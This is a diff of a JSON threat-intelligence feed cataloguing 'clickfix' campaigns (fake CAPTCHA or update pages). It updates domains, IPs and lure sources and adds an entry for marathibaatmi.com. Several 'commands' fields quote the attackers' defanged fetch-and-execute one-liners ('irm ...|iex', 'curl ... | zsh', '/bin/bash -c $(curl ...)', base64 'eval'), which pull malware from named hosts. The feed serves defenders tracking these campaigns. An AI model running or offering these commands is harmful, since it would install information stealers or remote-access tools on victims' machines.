@@ -5,7 +5,7 @@
   "short": "Fake checks that get victims to paste and run a command",
   "summary": "A fake CAPTCHA, browser update or error message, usually injected into a hacked legitimate website, copies a command to the clipboard and tells the victim to paste it into the Run dialog, a terminal or PowerShell. The command downloads and runs malware, typically an information stealer or a remote-access tool. Some campaigns fetch their next stage from a public blockchain so the hacked site never has to change."
  },
- "count": 6053,
+ "count": 6054,
  "indicators": [
   {
    "indicator": "06services.it",
@@ -730,24 +730,24 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/proliv2929' >/dev/null",
     "irm 'browse-gh-codes[.]beer/[id]'|iex",
+    "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/proliv2929' >/dev/null",
     "(irm 'hxxps[:]//t-trustrest[.]com/proliv2929/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|iex"
    ],
    "connects_to": [
+    "browse-gh-codes.beer",
     "t-trustrest.com",
     "xorados.com",
     "groverudder12.com",
-    "browse-gh-codes.beer",
     "img-codes-cloude.info",
     "codes-veri.beer",
     "ncheck-brows.beer",
-    "id-verfied.boats",
-    "jscdncloude.beer"
+    "id-verfied.boats"
    ],
    "lure_from": [
     "interseq.at",
     "makeverizyjar.info",
+    "jscdncloude.beer",
     "codes.caffe-img.com",
     "codes.browse-cdn.beer"
    ]
@@ -1358,6 +1358,7 @@
     "trek-72.com",
     "t-trustrest.com",
     "j7tracker.gb.net",
+    "cloudflare-verlfy.com",
     "github.pw",
     "t-trustresnew.com",
     "trustchecknes.com"
@@ -1785,20 +1786,20 @@
    "actor_link": null,
    "commands": [
     "(irm 'hxxp[:]//hagosuro[.]lc/dantestraff18/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})|iex",
-    "(irm 'hxxps[:]//lepafonso[.]bz/proliv_dante/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|&('i'+'e'+'x')",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex;"
+    "irm 'browse-gh-codes[.]beer/[id]'|iex;",
+    "(irm 'hxxps[:]//lepafonso[.]bz/proliv_dante/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|&('i'+'e'+'x')"
    ],
    "connects_to": [
     "hagosuro.lc",
-    "lepafonso.bz",
     "browse-gh-codes.beer",
+    "lepafonso.bz",
     "codes-veri.beer",
     "img-codes-cloude.info",
-    "ncheck-brows.beer",
-    "jscdncloude.beer"
+    "ncheck-brows.beer"
    ],
    "lure_from": [
     "id-verfied.boats",
+    "jscdncloude.beer",
     "codes.caffe-img.com",
     "codes.browse-cdn.beer",
     "jjjducodes.beer",
@@ -5515,10 +5516,10 @@
     "codes-veri.beer",
     "browse-login.info",
     "img-codes-cloude.info",
-    "ncheck-brows.beer",
-    "jscdncloude.beer"
+    "ncheck-brows.beer"
    ],
    "lure_from": [
+    "jscdncloude.beer",
     "codes.caffe-img.com",
     "codes.browse-cdn.beer",
     "jjjducodes.beer"
@@ -6733,10 +6734,10 @@
     "codes-veri.beer",
     "browse-login.info",
     "img-codes-cloude.info",
-    "ncheck-brows.beer",
-    "jscdncloude.beer"
+    "ncheck-brows.beer"
    ],
    "lure_from": [
+    "jscdncloude.beer",
     "codes.caffe-img.com",
     "codes.browse-cdn.beer",
     "jjjducodes.beer"
@@ -6792,6 +6793,7 @@
     "ncheck-brows.beer"
    ],
    "lure_from": [
+    "jscdncloude.beer",
     "codes.caffe-img.com",
     "codes.browse-cdn.beer",
     "jjjducodes.beer"
@@ -14008,16 +14010,16 @@
    "commands": [
     "irm 'browse-gh-codes[.]beer/[id]'|iex",
     "irm 'id-verfied.boats/[id]'|iex;",
-    "irm 'jscdncloude[.]beer/[id]'|iex;"
+    "irm 'codes-veri[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "browse-gh-codes.beer",
     "id-verfied.boats",
-    "jscdncloude.beer",
     "codes-veri.beer",
     "browse-login.info",
     "img-codes-cloude.info",
-    "ncheck-brows.beer"
+    "ncheck-brows.beer",
+    "jscdncloude.beer"
    ],
    "lure_from": [
     "codes.caffe-img.com",
@@ -51668,11 +51670,25 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "2a06:98c1:3121::3",
+   "ip": "188.114.97.3",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
    "ips": [
+    {
+     "ip": "104.21.70.144",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-12-05",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "172.67.136.187",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-12-05",
+     "last_seen": "2026-12-06"
+    },
     {
      "ip": "188.114.96.3",
      "asn": "AS13335",
@@ -51692,20 +51708,6 @@
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-12-04",
-     "last_seen": "2026-12-06"
-    },
-    {
-     "ip": "104.21.70.144",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-12-05",
-     "last_seen": "2026-12-06"
-    },
-    {
-     "ip": "172.67.136.187",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-12-05",
      "last_seen": "2026-12-06"
     }
    ],
@@ -52752,9 +52754,13 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/1d34ada-114e-43c6-b277-9805448b8Df/BE5-4532-a7E5-AE1a29 | IEX"
+    "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/1d34ada-114e-43c6-b277-9805448b8Df/BE5-4532-a7E5-AE1a29 | IEX",
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '3a7d7dxu[.]goldkeybenefits[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "IRM gitlab[.]com/roza-1984y/4abc-8fa8-[id]/-/raw/main/80-41e7-af67-[id] | IEX"
    ],
-   "connects_to": [],
+   "connects_to": [
+    "3a7d7dxu.goldkeybenefits.com"
+   ],
    "lure_from": []
   },
   {
@@ -53067,8 +53073,8 @@
     "escapeai.live",
     "cosmical2049.com",
     "2.56.127.220",
-    "45.158.199.240",
     "brisk-thistle-taerfliae.pro",
+    "45.158.199.240",
     "fallowteofploaum.pro",
     "daisktroalpreoa.pro",
     "91.108.240.168"
@@ -54654,9 +54660,9 @@
    "lure_from": [
     "thu-ipad-03.cfd",
     "mon-blanc-02.cfd",
+    "newhurodl.org",
     "biboiboboorl.org",
     "hyyuuuuikooonyaa.org",
-    "newhurodl.org",
     "yaponovosh.org",
     "efreitorher.org"
    ]
@@ -70681,9 +70687,9 @@
    "lure_from": [
     "interseq.at",
     "ncheck-brows.beer",
+    "browse-gh-codes.beer",
     "id-verfied.boats",
     "codes.caffe-img.com",
-    "browse-gh-codes.beer",
     "jscdncloude.beer",
     "codes.browse-cdn.beer",
     "jjjducodes.beer",
@@ -114245,10 +114251,10 @@
     "img-codes-cloude.info",
     "codes-veri.beer",
     "id-verfied.boats",
-    "ncheck-brows.beer",
-    "jscdncloude.beer"
+    "ncheck-brows.beer"
    ],
    "lure_from": [
+    "jscdncloude.beer",
     "codes.caffe-img.com",
     "codes.browse-cdn.beer",
     "jjjducodes.beer"
@@ -131625,10 +131631,10 @@
     "browse-login.info",
     "img-codes-cloude.info",
     "id-verfied.boats",
-    "ncheck-brows.beer",
-    "jscdncloude.beer"
+    "ncheck-brows.beer"
    ],
    "lure_from": [
+    "jscdncloude.beer",
     "codes.caffe-img.com",
     "codes.browse-cdn.beer",
     "jjjducodes.beer"
@@ -134254,6 +134260,7 @@
     "trek-72.com",
     "t-trustrest.com",
     "j7tracker.gb.net",
+    "cloudflare-verlfy.com",
     "github.pw",
     "t-trustresnew.com",
     "trustchecknes.com"
@@ -158782,8 +158789,7 @@
     "codes-veri.beer",
     "browse-login.info",
     "ncheck-brows.beer",
-    "jscdncloude.beer",
-    "cloud-browse.codes"
+    "jscdncloude.beer"
    ],
    "lure_from": [
     "id-verfied.boats",
@@ -170704,8 +170710,8 @@
     "irm 'codes[.]browse-cdn[.]beer/[id]'|iex"
    ],
    "connects_to": [
-    "ncheck-brows.beer",
     "browse-gh-codes.beer",
+    "ncheck-brows.beer",
     "codes.browse-cdn.beer",
     "id-verfied.boats"
    ],
@@ -192791,6 +192797,191 @@
    "lure_from": []
   },
   {
+   "indicator": "marathibaatmi.com",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": "device-code-lab",
+   "role": "Phishing page",
+   "status": "online",
+   "first_seen": "2026-11-30",
+   "last_seen": "2026-12-06",
+   "last_online": "2026-12-06",
+   "offline_since": null,
+   "url": "https://marathibaatmi.com/",
+   "brand": null,
+   "product": null,
+   "hosting": "Hostinger",
+   "dns": "dns-parking.com",
+   "ip": "195.35.60.49",
+   "asn": "AS47583",
+   "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+   "country": "US",
+   "ips": [
+    {
+     "ip": "195.35.60.49",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "217.65.156.217",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "2a02:4780:84:b2e7:6420:61fb:d586:a086",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-02",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "191.101.104.97",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "2.57.91.250",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "2.57.91.4",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "2a02:4780:1d:402e:c673:527:982e:7f46",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "2a02:4780:44:1815:4d4c:8e7f:aae4:240e",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "2a02:4780:44:7127:6e3f:6817:55a3:8413",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "2a02:4780:7f:f30b:1a02:e86f:6f8b:1eec",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "2a02:4780:80:544a:7d36:8477:561d:acf7",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "2a02:4780:84:3f44:8139:10d2:2840:5815",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "2a02:4780:84:7fc1:7077:b6cc:18c:476b",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "84.32.84.11",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "84.32.84.56",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "88.222.222.137",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "92.113.16.151",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "92.113.16.239",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "92.113.23.35",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-06"
+    },
+    {
+     "ip": "195.35.60.47",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-12-01",
+     "last_seen": "2026-12-05"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "marathibaatmi.com",
+     "status": "online",
+     "first_seen": "2026-11-30",
+     "last_seen": "2026-12-06"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "irm 'browse-gh-codes[.]beer/[id]'|iex",
+    "# Check Code: [id] _551b=333424;eval \"$(printf '%s' '[encoded]'|base64 -d)\"",
+    "# Check Code: [id] _acbb=b2b8ec;eval \"$(printf '%s' '[encoded]'|base64 -d)\""
+   ],
+   "connects_to": [
+    "browse-gh-codes.beer",
+    "policysync.pro",
+    "codes-veri.beer"
+   ],
+   "lure_from": []
+  },
+  {
    "indicator": "marcela-beran.de",
    "type": "domain",
    "category": "clickfix",
@@ -197197,10 +197388,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "IRM gitlab[.]com/amber-ffa-f15a6b/01a1db1b-d21d-70c0-971b-[id]/-/raw/main/01a1db1b-d21d-70c0-971b-[id] | IEX",
-    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'glms1zlw[.]lostpassion[.]com/?ublib=b6102762-6718-4818-bf0a-[id]')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '06qhfazm[.]goldkeybenefits[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "IRM gitlab[.]com/roza-1984y/4abc-8fa8-[id]/-/raw/main/80-41e7-af67-[id] | IEX",
+    "IRM gitlab[.]com/amber-ffa-f15a6b/01a1db1b-d21d-70c0-971b-[id]/-/raw/main/01a1db1b-d21d-70c0-971b-[id] | IEX"
    ],
    "connects_to": [
+    "06qhfazm.goldkeybenefits.com",
     "glms1zlw.lostpassion.com"
    ],
    "lure_from": []
@@ -206714,6 +206907,7 @@
     "trek-72.com",
     "t-trustrest.com",
     "j7tracker.gb.net",
+    "cloudflare-verlfy.com",
     "github.pw",
     "t-trustresnew.com",
     "trustchecknes.com"
@@ -217224,6 +217418,7 @@
     "trek-72.com",
     "t-trustrest.com",
     "j7tracker.gb.net",
+    "cloudflare-verlfy.com",
     "github.pw",
     "t-trustresnew.com",
     "trustchecknes.com"
@@ -225939,10 +226134,10 @@
     "id-verfied.boats",
     "codes-veri.beer",
     "img-codes-cloude.info",
-    "ncheck-brows.beer",
-    "jscdncloude.beer"
+    "ncheck-brows.beer"
    ],
    "lure_from": [
+    "jscdncloude.beer",
     "codes.caffe-img.com",
     "codes.browse-cdn.beer",
     "jjjducodes.beer",
@@ -245746,6 +245941,7 @@
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/renf4y77/4e56-a2a2-[id]/8C-1B-FA-41-29-2A | IEX"
    ],
    "connects_to": [
+    "y0wkzvym.goldkeybenefits.com",
     "j7jys6ol.bulanfull.rest",
     "bj4ujduy.berzob.org",
     "ubfdq2xz.dambo.store",
@@ -250757,6 +250953,7 @@
     "trek-72.com",
     "t-trustrest.com",
     "j7tracker.gb.net",
+    "cloudflare-verlfy.com",
     "github.pw",
     "t-trustresnew.com",
     "trustchecknes.com"
@@ -252754,10 +252951,10 @@
     "browse-login.info",
     "img-codes-cloude.info",
     "ncheck-brows.beer",
-    "id-verfied.boats",
-    "jscdncloude.beer"
+    "id-verfied.boats"
    ],
    "lure_from": [
+    "jscdncloude.beer",
     "codes.caffe-img.com",
     "codes.browse-cdn.beer",
     "jjjducodes.beer"
@@ -258775,9 +258972,9 @@
     "cloudeccentric.cc",
     "interseq.at",
     "thu-ipad-03.cfd",
+    "newhurodl.org",
     "mon-blanc-02.cfd",
     "abcsgftr.cc",
-    "newhurodl.org",
     "biboiboboorl.org",
     "mango-oyster.cfd",
     "hyyuuuuikooonyaa.org",
@@ -279325,11 +279522,11 @@
     "browse-login.info",
     "img-codes-cloude.info",
     "ncheck-brows.beer",
-    "id-verfied.boats",
-    "jscdncloude.beer"
+    "id-verfied.boats"
    ],
    "lure_from": [
     "interseq.at",
+    "jscdncloude.beer",
     "codes.caffe-img.com",
     "codes.browse-cdn.beer"
    ]
@@ -289077,10 +289274,10 @@
     "img-codes-cloude.info",
     "browse-login.info",
     "id-verfied.boats",
-    "ncheck-brows.beer",
-    "jscdncloude.beer"
+    "ncheck-brows.beer"
    ],
    "lure_from": [
+    "jscdncloude.beer",
     "codes.caffe-img.com",
     "codes.browse-cdn.beer",
     "jjjducodes.beer"
